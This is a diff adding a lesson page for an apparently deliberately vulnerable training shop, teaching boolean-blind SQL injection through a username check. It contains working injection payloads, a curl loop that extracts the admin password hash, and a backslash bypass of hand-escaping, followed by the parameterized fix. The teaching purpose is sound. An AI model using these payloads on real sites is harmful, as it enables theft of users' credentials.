@@ -1,0 +1,142 @@
+---
+id: sqli-boolean-blind
+category: A03
+vulnerability: SQL injection
+title: Is this username free? One bit at a time
+target: shop
+entry: register
+modes: vulnerable, naive, fixed
+order: 40
+cwe: CWE-89
+cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html
+source: shop/src/variants/sqli-boolean-blind
+---
+
+## What
+
+The Nordvik shop has a **Sign up** page. Before you register, it checks whether the username you
+want is free, and answers with exactly two sentences: "That username is already taken." or "That
+username is available." Nothing else is printed: no rows, no errors, no database messages.
+
+That is still enough. The query behind the check is built by pasting the username into SQL, so an
+attacker can ask the database *any* yes/no question and read the answer from those two sentences.
+One question gives one bit; asked a few hundred times, the bits spell out the admin's password
+hash. This is **boolean-based blind SQL injection**.
+
+## Demo
+
+**1. Vulnerable.** Type `erik.lund` in *Choose a username* and press Check: taken. Type `nobody.here`:
+available. Now make the username a *question*. The first condition is true, so the row for
+`erik.lund` is still found:
+
+```victim
+erik.lund' AND '1'='1
+```
+
+"Already taken." The second is false, so no row matches:
+
+```victim
+erik.lund' AND '1'='2
+```
+
+"Available." The page now answers true or false for any condition we put after the `AND`. Ask about
+the admin's password hash: does its first character equal `f`?
+
+```victim
+admin' AND substring(password_hash,1,1)='f' -- -
+```
+
+Taken: yes. And `0`?
+
+```victim
+admin' AND substring(password_hash,1,1)='0' -- -
+```
+
+Available: no. Sixteen possible characters, so at most sixteen questions per character; `char(32)`
+means 32 characters.
+
+**2. The same attack from the attacker box.** A loop asks the questions for us: for each of the
+first eight positions it tries every hex digit and prints the one the page calls "taken":
+
+```attacker-terminal
+for i in $(seq 1 8); do for c in 0 1 2 3 4 5 6 7 8 9 a b c d e f; do curl -s -G http://shop:3000/v/sqli-boolean-blind/vulnerable/register --data-urlencode "customer=admin' AND substring(password_hash,$i,1)='$c' -- -" | grep -q 'already taken' && { printf %s "$c"; break; }; done; done; echo
+```
+
+It prints `fa19d0b2`, the start of the admin's hash from the earlier lessons. (Change `seq 1 8`
+to `seq 1 32` for the whole hash.)
+
+**3. Naive fix.** Switch to *Naive fix* (press `2`) and try the true condition again:
+
+```victim
+erik.lund' AND '1'='1
+```
+
+"Available" even though `erik.lund` exists: the shop now escapes every `'` as `\'`, so the whole
+text is one username nobody has. The question can no longer be asked. But the escape character
+itself is not escaped. A backslash in front of the quote turns the shop's `\'` into `\\'`: an
+escaped backslash, then a quote that ends the string. And comparing numbers needs no quotes:
+
+```victim
+x\' OR ascii(substring((SELECT password_hash FROM users WHERE id=1),1,1))=102 -- -
+```
+
+"Already taken": the first character's code is 102, an `f`. With `=48` (a `0`) it says "available".
+
+**4. Fixed.** Switch to *Fixed* (press `3`): `erik.lund` is taken and every payload is just a
+username nobody has.
+
+## Why
+
+This is the line in `vulnerable.ts` that builds the query:
+
+```ts
+const sql = `SELECT 1 FROM users WHERE username = '${name}'`;
+```
+
+With `admin' AND substring(password_hash,1,1)='f' -- -`, the database receives:
+
+```sql
+SELECT 1 FROM users WHERE username = 'admin' AND substring(password_hash,1,1)='f' -- -'
+```
+
+- The page only tests whether a row came back. That one bit (a row, or no row) is the oracle:
+  the attacker's condition decides which of the two sentences is printed.
+- `substring(password_hash, i, 1)` picks one character of the hash, and `ascii(…)` turns it into a
+  number, so a comparison like `=102` or `> 100` can also be used. With numbers, a binary search
+  needs about seven questions per character instead of sixteen.
+- A database error is shown as "available", which hides the error but not the injection: a broken
+  query and a false condition look the same, and a working one is still readable.
+- Nothing was printed except two fixed sentences, and the secret still leaked. Hiding the output
+  slows the attacker down; it does not remove the flaw.
+
+## Fix
+
+One change, in `fixed.ts`:
+
+```ts
+const [rows] = await db.execute("SELECT 1 FROM users WHERE username = ?", [name]);
+```
+
+- **Bind the value.** The username is sent apart from the query text, so quotes, `AND` and `--`
+  in it are only characters of a name that does not exist.
+
+**Why the naive fix failed.** It escaped by hand, and hand-made escaping misses cases:
+
+- the escape character itself: a `\` in the input swallows the `\` the shop adds, which frees the quote;
+- the character set and mode of the connection decide what counts as a quote or an escape, and
+  the shop's code does not know them;
+- in a numeric context (`WHERE id = ${id}`) there is no quote to escape at all.
+
+Never escape by hand; bind. An aside: a page that shows nothing at all can still be read through
+time. MySQL's `SLEEP()` makes the answer arrive late instead of different, which is the next lesson.
+
+The diff below is the real change between the vulnerable and the fixed code:
+
+## Recap
+
+- A page that only says "taken" or "available" is still an oracle: one yes/no answer, asked often
+  enough, reads the whole database.
+- Hiding errors and output is not a fix. Bind every value as a parameter.
+- Don't escape quotes by hand: the escape character, the character set and numeric contexts break it.
+- Weakness: [CWE-89: Improper Neutralization of Special Elements used in an SQL Command](https://cwe.mitre.org/data/definitions/89.html).
+- Further reading: the [OWASP SQL Injection Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html).
